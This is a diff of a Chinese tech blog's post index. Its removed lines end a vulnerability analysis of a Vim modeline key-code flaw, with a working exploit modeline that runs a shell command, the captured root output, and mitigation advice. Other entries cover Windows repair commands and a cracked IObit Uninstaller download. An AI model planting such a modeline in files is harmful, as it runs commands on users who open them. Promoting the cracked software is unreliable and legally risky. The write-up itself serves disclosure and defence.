-<p>statusline 的  <code>%&#123;...&#125;</code>  表达式是在 sandbox 里求值的。这一点能直接验证： <code>set statusline=%&#123;writefile(['x'],'/tmp/sb_w')&#125;</code>  报 E48，文件没写出来。同一个表达式里写  <code>let &amp;t_xx=</code>  却能过。</p>
-<p>于是 1608 上的 modeline 可以改成这样：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">!id &gt; /tmp/pwn_sb6_marker</span><br><span class="line"> vim: set statusline=%&#123;execute([&quot;let&amp;t_\\xf2\\x3a=&#x27;\\x1b[2;2R&#x27;&quot;,\ &quot;let&amp;t_\\xf2\\x12=&#x27;\\x1b[3&#x27;&quot;,\ &quot;let&amp;t_\\xf2\\x0c=&#x27;;1R&#x27;&quot;,\ &quot;let&amp;t_KA=&#x27;\\x1b[&gt;&#x27;&quot;])&#125;:</span><br></pre></td></tr></table></figure>
-<p>三个细节：</p>
-<ul>
-<li><code>:set</code>  会把  <code>\\</code>  还原成一个  <code>\</code> ，文件里写  <code>\\xf2</code> ，选项里的字符串是  <code>\xf2</code> ，Vim 字符串字面量再把它变成 0xF2 字节</li>
-<li>键名固定 4 字节： <code>t_</code>  加  <code>0xF2</code>  加  <code>0x3a</code> （冒号）正好对上  <code>&lt;Char-58&gt;</code> ， <code>0x12</code> 、 <code>0x0c</code>  对应  <code>&lt;C-R&gt;</code> 、 <code>&lt;C-L&gt;</code> ，第四个用  <code>t_KA</code> （ <code>&lt;kEnter&gt;</code> ），不用在文件里塞裸 0x0d</li>
-<li>这条路径要  <code>set modelineexpr</code> （默认关）和  <code>set nomodelinestrict</code> （默认开），因为 statusline 不在 modeline 白名单里；键码本身不受白名单管，所以 1607 的原始 PoC 不需要关它</li>
-</ul>
-<p>1608 上跑出来：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ cat /tmp/pwn_sb6_marker</span><br><span class="line">uid=0(root) gid=0(root) groups=0(root)</span><br></pre></td></tr></table></figure>
-<p><code>:set termcap</code>  里四项都被改写：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">&lt;:&gt;         ^[[2;2R</span><br><span class="line">&lt;C-R&gt;       ^[[3</span><br><span class="line">&lt;C-L&gt;       ;1R</span><br><span class="line">&lt;kEnter&gt;    ^[[&gt;</span><br></pre></td></tr></table></figure>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798490304784-0u5g7-fig4_1608_chain.png?v=2" alt="1608 上的重新接链" /></p>
-<h2 id="tags-文件这条路只走了一半"><a class="anchor" href="#tags-文件这条路只走了一半">#</a> tags 文件这条路只走了一半</h2>
-<p>Corgea 那篇提到 tags 文件也能在 sandbox 里设键码。1608 上实测确实如此：带命令的 tags 条目， <code>:tag foo</code>  之后  <code>set termcap</code>  里能看到  <code>&lt;:&gt;</code> 、 <code>&lt;C-R&gt;</code> 、 <code>&lt;C-L&gt;</code>  被改掉。但  <code>:tag</code>  之后 Vim 不再发光标位置查询，DA2 应答也被 termresponse 逻辑吃掉，链停在「键码已设、没有触发」这一步，没走完。</p>
-<p>还试过在 tags 命令后面接一句 echo，想把 ESC [6n 原样写到终端，让终端回一份光标位置报告来触发刚设好的键码。Vim 在 echo 时会把控制字符显示成 ^[，终端收到的是字面量，不会回话，这条路也停住了。</p>
-<h2 id="修法"><a class="anchor" href="#修法">#</a> 修法</h2>
-<p>在  <code>set_option_value()</code>  的 t_xx 分支补一个 sandbox 判断就行，或者让  <code>find_key_option()</code>  之后统一走  <code>validate_opt_idx()</code> 。在那之前：升级到 9.2.1608，或者  <code>set nomodeline</code> ，或者用 gVim（gVim 不消费终端应答）。</p>
-<p><code>set nomodeline</code>  只关掉文件里的 modeline，挡不住 statusline 那种表达式路径；要一起挡，得让  <code>modelineexpr</code>  保持默认关、 <code>modelinestrict</code>  留在开的位置。</p>
-<h2 id="附复现包"><a class="anchor" href="#附复现包">#</a> 附：复现包</h2>
-<p>harness、两版 PoC 文件、tags 文件和三次运行的原始日志打包，md5 是 f7f11f4b9ee53aed2cd7e8a101ab3d28。</p>
-<p>参考：GHSA-f7c2-f595-5frh（<span class="exturl" data-url="aHR0cDovL2dpdGh1Yi5jb20vdmltL3ZpbS9zZWN1cml0eS9hZHZpc29yaWVzL0dIU0EtZjdjMi1mNTk1LTVmcmglRUYlQkMlODklRTMlODAlODFjb21taXQ=">github.com/vim/vim/security/advisories/GHSA-f7c2-f595-5frh）、commit</span> d94aed75ce6b（patch 9.2.1608）、Corgea 12 月 28 日的文章（<span class="exturl" data-url="aHR0cDovL2NvcmdlYS5jb20vcmVzZWFyY2gvdmltLW1vZGVsaW5lLWtleS1jb2RlLWNvbW1hbmQtZXhlY3V0aW9uLWN2ZS0yMDI2LTE2MDU5MS1kZWNlbWJlci0yMDI2JUVGJUJDJTg5JUUzJTgwJTgy">corgea.com/research/vim-modeline-key-code-command-execution-cve-2026-160591-december-2026）。</span></p>
-]]></content>
-      <categories>
-        <category>安全研究</category>
-      </categories>
-      <tags>
-        <tag>漏洞分析</tag>
-        <tag>CVE-2026-160591</tag>
-        <tag>Vim</tag>
-        <tag>modeline</tag>
-        <tag>sandbox</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>win10系统重置教程(可进入系统)</title>
     <url>/2022/01/26/win10%E7%B3%BB%E7%BB%9F%E9%87%8D%E7%BD%AE%E6%95%99%E7%A8%8B-%E5%8F%AF%E8%BF%9B%E5%85%A5%E7%B3%BB%E7%BB%9F/</url>
     <content><![CDATA[<p><strong>键盘按 WIN+I 打开 WIn10/11 的系统设置；</strong></p>
@@ -5677,6 +5883,76 @@
       <tags>
         <tag>重置</tag>
       </tags>
+  </entry>
+  <entry>
+    <title>修复系统</title>
+    <url>/2022/01/27/%E4%BF%AE%E5%A4%8D%E7%B3%BB%E7%BB%9F/</url>
+    <content><![CDATA[<h1 id="一般电脑修复"><a class="anchor" href="#一般电脑修复">#</a> 一般电脑修复</h1>
+<p><img data-src="https://image.wawacm.com/wawacdn/202201271820838.png" alt="" /></p>
+<p>1. 单击开始菜单栏，输入 CMD，然后右键命令提示符，选择以管理员身份运行；</p>
+<p><img data-src="https://image.wawacm.com/wawacdn/202201271825151.png" alt="" /></p>
+<ol start="2">
+<li>
+<p>在命令提示符框中输入：</p>
+<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">sfc&#x2F;scannow</span><br></pre></td></tr></table></figure>
+<p>（可直接复制粘贴）。</p>
+</li>
+<li>
+<p>然后回车；</p>
+</li>
+<li>
+<p>等待大约 5 分钟的样子，如果系统有错误文件，就能检测并修复系统中出错的文件；</p>
+</li>
+</ol>
+<p><img data-src="https://image.wawacm.com/wawacdn/202201271826742.png" alt="" /></p>
+<p>5. 在开始菜单栏搜索 powershell ，同样右键以管理员身份运行；在命令提示符下键入以下命令：</p>
+<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">DISM.exe &#x2F;Online &#x2F;Cleanup-image &#x2F;Restorehealth</span><br></pre></td></tr></table></figure>
+<p>回车即可；</p>
+<p><img data-src="https://image.wawacm.com/wawacdn/202201271912416.png" alt="" /></p>
+<h1 id="其他修复"><a class="anchor" href="#其他修复">#</a> 其他修复</h1>
+<p>其他修复命令 (在 CMD 下使用，以下命令仅修复特定系统错误)</p>
+<p>(1) 检查引导是否损坏的命令：</p>
+<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">bcdedit &#x2F;enum</span><br></pre></td></tr></table></figure>
+<p>(2) 找到坏扇区并恢复可读取的信息的命令：</p>
+<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">chkdsk &#x2F;r</span><br></pre></td></tr></table></figure>
+<p>(4) 修复 Windows 10 的主引导记录并重建 BCD 配置文件的命令：</p>
+<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">BOOTREC &#x2F;SCANOS</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;FIXMBR</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;FIXBOOT</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;REBUILDBCD</span><br><span class="line"></span><br><span class="line"></span><br></pre></td></tr></table></figure>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>系统</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>公告-2022/1/27</title>
+    <url>/2022/01/27/%E5%85%AC%E5%91%8A-2022-1-27/</url>
+    <content><![CDATA[<h1 id="1网站ssl安全"><a class="anchor" href="#1网站ssl安全">#</a> 1. 网站 SSL 安全</h1>
+<p>娃娃团队现在开始对旗下的所有静态网站，考虑到访问速度原因，解除网站 SSL 强制跳转 (并不代表不启用 SSL)；</p>
+<p>动态网站按照惯例强制跳转，并且采用最新的 SSL 加密方式；</p>
+<h1 id="2问答关闭"><a class="anchor" href="#2问答关闭">#</a> 2. 问答关闭</h1>
+<p>问答系统由于用户访问较少以及提问方式复杂等原因，于现在开始正式关站，全部线路暂停访问。</p>
+<h1 id="3云黑系统"><a class="anchor" href="#3云黑系统">#</a> 3. 云黑系统</h1>
+<p>娃娃团队于 2020/1/24 正式上线<span class="exturl" data-url="aHR0cHM6Ly9jaGVhdC53YXdhY20uY29tLw==">云黑系统</span></p>
+<h1 id="4境外与境内网站公布"><a class="anchor" href="#4境外与境内网站公布">#</a> 4. 境外与境内网站公布</h1>
+<p>娃娃团队考虑到中国大陆境内采取 ICP 备案，且路由线路问题，采取境内外分线分域名模式。</p>
+<p>娃娃团队官方博客：</p>
+<p><span class="exturl" data-url="aHR0cDovL2Jsb2cud2F3YWNtLmNvbS8=">境内线路</span></p>
+<p><a href="http://blog.wxl.pw/">境外线路</a></p>
+<p>官网:</p>
+<p><span class="exturl" data-url="aHR0cDovL29zLndhd2FjbS5jb20v">境内线路</span></p>
+<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3Lw==">境外线路</span></p>
+<p>其他网站无影响；</p>
+<h1 id="5网站防御"><a class="anchor" href="#5网站防御">#</a> 5. 网站防御</h1>
+<p>娃娃团队对 sec，love，cheat 等网站加入了 WAF 防御</p>
+<p>海外采取 CF PRO 版加回原 WAF 中间节点加源站主机云锁防御</p>
+<p>国内采取融合 CDN 加回原 WAF 中间节点加源站主机安全狗防御</p>
+<p>SEC 的 CC 防御测试：95M DDOS 防御测试 (因加入了 CDN 仅测试源站):150G</p>
+<p>love 的 CC 防御测试：5M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
+<p>cheat 的 CC 防御测试：30M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
+<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3">www.yava.pw</span> 、 <span class="exturl" data-url="aHR0cDovL2Fib3V0Lndhd2FjbS5jb20=">about.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL3JhbmRvbXBhc3Mud2F3YWNtLmNvbQ==">randompass.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL2ltYWdlY29tcHJlc3Npb24ud2F3YWNtLmNvbQ==">imagecompression.wawacm.com</span>、blog.wxl.pw 无视任何攻击；</p>
+]]></content>
   </entry>
   <entry>
     <title>wolfSSL 5.9.2 到 5.9.6 的 X509_verify_cert 候选重试行为差异</title>
@@ -5876,76 +6152,6 @@
       </tags>
   </entry>
   <entry>
-    <title>修复系统</title>
-    <url>/2022/01/27/%E4%BF%AE%E5%A4%8D%E7%B3%BB%E7%BB%9F/</url>
-    <content><![CDATA[<h1 id="一般电脑修复"><a class="anchor" href="#一般电脑修复">#</a> 一般电脑修复</h1>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201271820838.png" alt="" /></p>
-<p>1. 单击开始菜单栏，输入 CMD，然后右键命令提示符，选择以管理员身份运行；</p>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201271825151.png" alt="" /></p>
-<ol start="2">
-<li>
-<p>在命令提示符框中输入：</p>
-<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">sfc&#x2F;scannow</span><br></pre></td></tr></table></figure>
-<p>（可直接复制粘贴）。</p>
-</li>
-<li>
-<p>然后回车；</p>
-</li>
-<li>
-<p>等待大约 5 分钟的样子，如果系统有错误文件，就能检测并修复系统中出错的文件；</p>
-</li>
-</ol>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201271826742.png" alt="" /></p>
-<p>5. 在开始菜单栏搜索 powershell ，同样右键以管理员身份运行；在命令提示符下键入以下命令：</p>
-<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">DISM.exe &#x2F;Online &#x2F;Cleanup-image &#x2F;Restorehealth</span><br></pre></td></tr></table></figure>
-<p>回车即可；</p>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201271912416.png" alt="" /></p>
-<h1 id="其他修复"><a class="anchor" href="#其他修复">#</a> 其他修复</h1>
-<p>其他修复命令 (在 CMD 下使用，以下命令仅修复特定系统错误)</p>
-<p>(1) 检查引导是否损坏的命令：</p>
-<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">bcdedit &#x2F;enum</span><br></pre></td></tr></table></figure>
-<p>(2) 找到坏扇区并恢复可读取的信息的命令：</p>
-<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">chkdsk &#x2F;r</span><br></pre></td></tr></table></figure>
-<p>(4) 修复 Windows 10 的主引导记录并重建 BCD 配置文件的命令：</p>
-<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">BOOTREC &#x2F;SCANOS</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;FIXMBR</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;FIXBOOT</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;REBUILDBCD</span><br><span class="line"></span><br><span class="line"></span><br></pre></td></tr></table></figure>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>系统</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>公告-2022/1/27</title>
-    <url>/2022/01/27/%E5%85%AC%E5%91%8A-2022-1-27/</url>
-    <content><![CDATA[<h1 id="1网站ssl安全"><a class="anchor" href="#1网站ssl安全">#</a> 1. 网站 SSL 安全</h1>
-<p>娃娃团队现在开始对旗下的所有静态网站，考虑到访问速度原因，解除网站 SSL 强制跳转 (并不代表不启用 SSL)；</p>
-<p>动态网站按照惯例强制跳转，并且采用最新的 SSL 加密方式；</p>
-<h1 id="2问答关闭"><a class="anchor" href="#2问答关闭">#</a> 2. 问答关闭</h1>
-<p>问答系统由于用户访问较少以及提问方式复杂等原因，于现在开始正式关站，全部线路暂停访问。</p>
-<h1 id="3云黑系统"><a class="anchor" href="#3云黑系统">#</a> 3. 云黑系统</h1>
-<p>娃娃团队于 2020/1/24 正式上线<span class="exturl" data-url="aHR0cHM6Ly9jaGVhdC53YXdhY20uY29tLw==">云黑系统</span></p>
-<h1 id="4境外与境内网站公布"><a class="anchor" href="#4境外与境内网站公布">#</a> 4. 境外与境内网站公布</h1>
-<p>娃娃团队考虑到中国大陆境内采取 ICP 备案，且路由线路问题，采取境内外分线分域名模式。</p>
-<p>娃娃团队官方博客：</p>
-<p><span class="exturl" data-url="aHR0cDovL2Jsb2cud2F3YWNtLmNvbS8=">境内线路</span></p>
-<p><a href="http://blog.wxl.pw/">境外线路</a></p>
-<p>官网:</p>
-<p><span class="exturl" data-url="aHR0cDovL29zLndhd2FjbS5jb20v">境内线路</span></p>
-<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3Lw==">境外线路</span></p>
-<p>其他网站无影响；</p>
-<h1 id="5网站防御"><a class="anchor" href="#5网站防御">#</a> 5. 网站防御</h1>
-<p>娃娃团队对 sec，love，cheat 等网站加入了 WAF 防御</p>
-<p>海外采取 CF PRO 版加回原 WAF 中间节点加源站主机云锁防御</p>
-<p>国内采取融合 CDN 加回原 WAF 中间节点加源站主机安全狗防御</p>
-<p>SEC 的 CC 防御测试：95M DDOS 防御测试 (因加入了 CDN 仅测试源站):150G</p>
-<p>love 的 CC 防御测试：5M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
-<p>cheat 的 CC 防御测试：30M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
-<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3">www.yava.pw</span> 、 <span class="exturl" data-url="aHR0cDovL2Fib3V0Lndhd2FjbS5jb20=">about.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL3JhbmRvbXBhc3Mud2F3YWNtLmNvbQ==">randompass.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL2ltYWdlY29tcHJlc3Npb24ud2F3YWNtLmNvbQ==">imagecompression.wawacm.com</span>、blog.wxl.pw 无视任何攻击；</p>
-]]></content>
-  </entry>
-  <entry>
     <title>关闭系统更新</title>
     <url>/2023/03/19/%E5%85%B3%E9%97%AD%E7%B3%BB%E7%BB%9F%E6%9B%B4%E6%96%B0/</url>
     <content><![CDATA[<p>1、同时按下键盘的 Win+R 键，在弹出的运行框内输入 services.msc 后点确定。</p>
@@ -5958,6 +6164,102 @@
 ]]></content>
       <tags>
         <tag>更新</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>最强卸载工具 IObit Uninstaller 特别版</title>
+    <url>/2023/02/08/%E6%9C%80%E5%BC%BA%E5%8D%B8%E8%BD%BD%E5%B7%A5%E5%85%B7IObitUninstaller%E7%89%B9%E5%88%AB%E7%89%88/</url>
+    <content><![CDATA[<p><img data-src="https://image.wawacm.com/wawacdn/20221026111188788878.png" alt="" /></p>
+<p>IObit Uninstaller 是一款国外优秀的软件卸载工具，</p>
+<p>具有强制卸载、批量卸载、安装监视器、卸载 Windows 更新补丁、</p>
+<p>移除浏览器工具栏和插件、软件健康检查，文件粉碎功能。</p>
+<p><strong>更新日志</strong></p>
+<p>[v12.3]</p>
+<p>1. 安装监视器支持更多安装包格式，包括 MSI 安装包</p>
+<p>2. 添加了 Win11 BypassIO 的支持，以改进文件阅读</p>
+<p>3. 改进了扫描算法以支持检测和清理更多剩余残留</p>
+<p>4. 修复自动监视器偶尔无法监视 64 位安装包的问题</p>
+<p>5. 修复了软件更新器中偶尔更新失败</p>
+<p>6. 修复了所有已知错误</p>
+<p><strong>版本特点</strong></p>
+<p>去效验、破解永久专业版，不便携绿色单文件</p>
+<p>禁止自动强制创建烦人的 UAC 提权和卸载服务计划任务项</p>
+<p>脱离自动升级程序，禁止 AutoUpdate.exe 强制驻留进程</p>
+<p>删除：会驻留后台进程的安装跟踪器相关程序，用处不大</p>
+<p>删除：右键强制卸载和资源管理器文件粉碎按钮外壳扩展</p>
+<p>预设配置：启用简体中文，暗黑皮肤，卸载自动清卸载残留</p>
+<p>去菜单项：反馈，检查更新，用户手册，技术支持，在线支持</p>
+<p>下载地址:<span class="exturl" data-url="aHR0cHM6Ly93YXdhY20ubGFuem91dy5jb20vaU1ZZ0QwbXloMDNj">https://wawacm.lanzouw.com/iMYgD0myh03c</span></p>
+]]></content>
+  </entry>
+  <entry>
+    <title>电脑没有声音解决方案</title>
+    <url>/2020/10/10/%E7%94%B5%E8%84%91%E6%B2%A1%E6%9C%89%E5%A3%B0%E9%9F%B3%E8%A7%A3%E5%86%B3%E6%96%B9%E6%A1%88/</url>
+    <content><![CDATA[<p>电脑没有声音最常见的问题在于</p>
+<p><img data-src="https://ae01.alicdn.com/kf/Uec4256d264e34cc48b99124154f2442fF.jpg" alt="img" /></p>
+<p>1. 系统组件没有打开<br />
+ 2. 没有安装对应的驱动程序</p>
+<p>（win10)</p>
+<p>第一步，请右键右下角的声音图标，选择声音疑难解答，根据提示操作</p>
+<p>操作完成后，请打开您的杀毒软件，把启动项的声卡驱动给启用一下，并且重启</p>
+<p>若还没有声音....</p>
+<p>第二步</p>
+<p>建议打开驱动精灵，找到您的声卡驱动，点更新或者重新安装</p>
+<p>第三步</p>
+<p>打开您的声卡驱动选择输出的设备</p>
+<p>第四步</p>
+<p>右键此电脑 / 我的电脑，选择管理 - 打开设备管理 - 选择声音输入和输出，右键该驱动，选择回退驱动试试。</p>
+<p>若还是没有声音，建议您到您电脑官网下载对应驱动，并且排除外接设备或者硬件问题</p>
+<p>那如果是您插上了耳机有声音，但是其他的外接扬声器没有声音，应该是您声卡的配置错误或者该硬件问题，建议您拿此硬件到其他设备尝试。</p>
+<p>那如果重装了，您插上了耳机有声音，但是其他的外接扬声器没有声音，应该是您硬件问题，建议您拿此硬件到其他设备尝试。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>声音</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>电脑没网络解决方案</title>
+    <url>/2020/10/10/%E7%94%B5%E8%84%91%E6%B2%A1%E7%BD%91%E7%BB%9C%E8%A7%A3%E5%86%B3%E6%96%B9%E6%A1%88/</url>
+    <content><![CDATA[<p>电脑没网络？电脑没网络请提供以下回答！<br />
+请务必跟进回答。<br />
+1. 请问您是路由器还是直连运营商网线宽带拨号？<br />
+2. 如上题，如果您是路由器，请问您手机连接同电脑路由器能上网吗？<br />
+（若是宽带拨号则忽略 2）<br />
+3. 您是 win 几的系统呢？<br />
+4. 请您打开您电脑的杀毒软件，找到该杀毒软件的断网修复，若是修复失败，请提供相关截图。<br />
+5. 在左下角开始菜单栏里面搜索 cmd，请（一定要以管理员身份运行（如果没找到管理员选项，请右键）），</p>
+<p><img data-src="https://ae01.alicdn.com/kf/Ue6e7153dd4164fc8b41fc383c252ee57z.jpg" alt="img" /></p>
+<p>打开管理员的 CMD 后，请输入<br />
+ netsh winsock reset</p>
+<p><img data-src="https://ae01.alicdn.com/kf/Ue8cd61bd3b804037a2a8fd40b26f3b5aC.jpg" alt="img" /><br />
+（注意符号注意空格，本条命令的绝对可以执行的，若是您无法执行，一定是您未按说明处理）<br />
+输入好以上命令后，请按回车等待，并且接着输入<br />
+ netsh int ip reset c： \ resetlog.txt</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U7e0f05848c7b48f3ab50d801202e605cV.jpg" alt="img" /><br />
+ 输入完成后按回车，等待，并且接着输入<br />
+ sfc /scannow</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U0c1fab96e88448ce9b28476225ac8995H.jpg" alt="img" /><br />
+ 输入完成后，等进度条百分百，并且如果您是 win10 系统，请右键右下方的网络图标选中疑难解答，若非，请直接重启</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U1d739ae7043a4258afa9f974220b8641F.jpg" alt="img" /><br />
+6. 请提供本地连接 - 详细信息的截图（不懂打开本地连接，请百度）</p>
+<p><img data-src="https://ae01.alicdn.com/kf/Uca7b25e91e3644519c8cc990cd894499J.jpg" alt="img" /></p>
+<p><img data-src="https://ae01.alicdn.com/kf/U0f9657175ff24114bd724f5eec5f7f33Y.jpg" alt="img" /></p>
+<p>7. 请下载驱动精灵网卡版，然后重装网卡驱动<br />
+ 8. 把本地连接 - 属性 - ipv4 - 设为自动获取 ip 和自动获取 dns</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U36a95d91aac64dc88e2f2f958238c25eC.jpg" alt="img" /><img data-src="https://ae01.alicdn.com/kf/Ua12e86a04fbb4ebabb9af935b4b6f1a74.jpg" alt="img" /><br />
+9. 重启路由器<br />
+ 10. 笔记本电脑请按下 fn + 飞行模式图标或者 fn + 网络图标，看是否有网络，或者看您笔记本有没有物理按键禁用了网络。<br />
+如上解决方案，能解决百分之 99 的系统网络问题，若还是不行，可以尝试重装系统亦或者联系解决<br />
+如果您要联系解决，请务必跟进 1，2，3，4，6 发到群（325100701）里或者到问答社区提交问题 (<span class="exturl" data-url="aHR0cDovL2ltYWdlLndhd2FjbS5jb20=">image.wawacm.com</span>)!</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>网络</tag>
       </tags>
   </entry>
   <entry>
@@ -6442,102 +6744,6 @@
 ]]></content>
       <tags>
         <tag>蓝屏</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>最强卸载工具 IObit Uninstaller 特别版</title>
-    <url>/2023/02/08/%E6%9C%80%E5%BC%BA%E5%8D%B8%E8%BD%BD%E5%B7%A5%E5%85%B7IObitUninstaller%E7%89%B9%E5%88%AB%E7%89%88/</url>
-    <content><![CDATA[<p><img data-src="https://image.wawacm.com/wawacdn/20221026111188788878.png" alt="" /></p>
-<p>IObit Uninstaller 是一款国外优秀的软件卸载工具，</p>
-<p>具有强制卸载、批量卸载、安装监视器、卸载 Windows 更新补丁、</p>
-<p>移除浏览器工具栏和插件、软件健康检查，文件粉碎功能。</p>
-<p><strong>更新日志</strong></p>
-<p>[v12.3]</p>
-<p>1. 安装监视器支持更多安装包格式，包括 MSI 安装包</p>
-<p>2. 添加了 Win11 BypassIO 的支持，以改进文件阅读</p>
-<p>3. 改进了扫描算法以支持检测和清理更多剩余残留</p>
-<p>4. 修复自动监视器偶尔无法监视 64 位安装包的问题</p>
-<p>5. 修复了软件更新器中偶尔更新失败</p>
-<p>6. 修复了所有已知错误</p>
-<p><strong>版本特点</strong></p>
-<p>去效验、破解永久专业版，不便携绿色单文件</p>
-<p>禁止自动强制创建烦人的 UAC 提权和卸载服务计划任务项</p>
-<p>脱离自动升级程序，禁止 AutoUpdate.exe 强制驻留进程</p>
-<p>删除：会驻留后台进程的安装跟踪器相关程序，用处不大</p>
-<p>删除：右键强制卸载和资源管理器文件粉碎按钮外壳扩展</p>
-<p>预设配置：启用简体中文，暗黑皮肤，卸载自动清卸载残留</p>
-<p>去菜单项：反馈，检查更新，用户手册，技术支持，在线支持</p>
-<p>下载地址:<span class="exturl" data-url="aHR0cHM6Ly93YXdhY20ubGFuem91dy5jb20vaU1ZZ0QwbXloMDNj">https://wawacm.lanzouw.com/iMYgD0myh03c</span></p>
-]]></content>
-  </entry>
-  <entry>
-    <title>电脑没有声音解决方案</title>
-    <url>/2020/10/10/%E7%94%B5%E8%84%91%E6%B2%A1%E6%9C%89%E5%A3%B0%E9%9F%B3%E8%A7%A3%E5%86%B3%E6%96%B9%E6%A1%88/</url>
-    <content><![CDATA[<p>电脑没有声音最常见的问题在于</p>
-<p><img data-src="https://ae01.alicdn.com/kf/Uec4256d264e34cc48b99124154f2442fF.jpg" alt="img" /></p>
-<p>1. 系统组件没有打开<br />
- 2. 没有安装对应的驱动程序</p>
-<p>（win10)</p>
-<p>第一步，请右键右下角的声音图标，选择声音疑难解答，根据提示操作</p>
-<p>操作完成后，请打开您的杀毒软件，把启动项的声卡驱动给启用一下，并且重启</p>
-<p>若还没有声音....</p>
-<p>第二步</p>
-<p>建议打开驱动精灵，找到您的声卡驱动，点更新或者重新安装</p>
-<p>第三步</p>
-<p>打开您的声卡驱动选择输出的设备</p>
-<p>第四步</p>
-<p>右键此电脑 / 我的电脑，选择管理 - 打开设备管理 - 选择声音输入和输出，右键该驱动，选择回退驱动试试。</p>
-<p>若还是没有声音，建议您到您电脑官网下载对应驱动，并且排除外接设备或者硬件问题</p>
-<p>那如果是您插上了耳机有声音，但是其他的外接扬声器没有声音，应该是您声卡的配置错误或者该硬件问题，建议您拿此硬件到其他设备尝试。</p>
-<p>那如果重装了，您插上了耳机有声音，但是其他的外接扬声器没有声音，应该是您硬件问题，建议您拿此硬件到其他设备尝试。</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>声音</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>电脑没网络解决方案</title>
-    <url>/2020/10/10/%E7%94%B5%E8%84%91%E6%B2%A1%E7%BD%91%E7%BB%9C%E8%A7%A3%E5%86%B3%E6%96%B9%E6%A1%88/</url>
-    <content><![CDATA[<p>电脑没网络？电脑没网络请提供以下回答！<br />
-请务必跟进回答。<br />
-1. 请问您是路由器还是直连运营商网线宽带拨号？<br />
-2. 如上题，如果您是路由器，请问您手机连接同电脑路由器能上网吗？<br />
-（若是宽带拨号则忽略 2）<br />
-3. 您是 win 几的系统呢？<br />
-4. 请您打开您电脑的杀毒软件，找到该杀毒软件的断网修复，若是修复失败，请提供相关截图。<br />
-5. 在左下角开始菜单栏里面搜索 cmd，请（一定要以管理员身份运行（如果没找到管理员选项，请右键）），</p>
-<p><img data-src="https://ae01.alicdn.com/kf/Ue6e7153dd4164fc8b41fc383c252ee57z.jpg" alt="img" /></p>
-<p>打开管理员的 CMD 后，请输入<br />
- netsh winsock reset</p>
-<p><img data-src="https://ae01.alicdn.com/kf/Ue8cd61bd3b804037a2a8fd40b26f3b5aC.jpg" alt="img" /><br />
-（注意符号注意空格，本条命令的绝对可以执行的，若是您无法执行，一定是您未按说明处理）<br />
-输入好以上命令后，请按回车等待，并且接着输入<br />
- netsh int ip reset c： \ resetlog.txt</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U7e0f05848c7b48f3ab50d801202e605cV.jpg" alt="img" /><br />
- 输入完成后按回车，等待，并且接着输入<br />
- sfc /scannow</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U0c1fab96e88448ce9b28476225ac8995H.jpg" alt="img" /><br />
- 输入完成后，等进度条百分百，并且如果您是 win10 系统，请右键右下方的网络图标选中疑难解答，若非，请直接重启</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U1d739ae7043a4258afa9f974220b8641F.jpg" alt="img" /><br />
-6. 请提供本地连接 - 详细信息的截图（不懂打开本地连接，请百度）</p>
-<p><img data-src="https://ae01.alicdn.com/kf/Uca7b25e91e3644519c8cc990cd894499J.jpg" alt="img" /></p>
-<p><img data-src="https://ae01.alicdn.com/kf/U0f9657175ff24114bd724f5eec5f7f33Y.jpg" alt="img" /></p>
-<p>7. 请下载驱动精灵网卡版，然后重装网卡驱动<br />
- 8. 把本地连接 - 属性 - ipv4 - 设为自动获取 ip 和自动获取 dns</p>
